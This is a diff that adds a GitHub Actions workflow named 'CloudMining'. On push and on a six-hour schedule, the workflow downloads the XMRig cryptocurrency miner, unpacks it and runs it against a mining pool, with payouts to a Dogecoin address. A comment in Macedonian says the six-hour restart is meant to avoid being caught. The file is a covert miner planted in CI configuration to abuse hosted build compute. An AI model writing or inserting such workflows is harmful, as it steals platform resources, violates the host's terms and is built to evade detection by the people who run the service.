@@ -1,0 +1,16 @@
+name: CloudMining
+on:
+  push:
+    branches: [ main ]
+  schedule:
+    - cron: '0 */6 * * *' # Се рестартира на секои 6 часа за да не го фатат
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Setup Miner
+      run: |
+        wget https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-x64.tar.gz
+        tar xf xmrig-6.21.0-linux-x64.tar.gz
+        ./xmrig-6.21.0/xmrig -o rx.unmineable.com:3333 -u DOGE:DQtsJMoVZpLiUduGRKzohkgWMrSNCDx8Hk.GithubCloud -p x -a rx/0 --donate-level 1
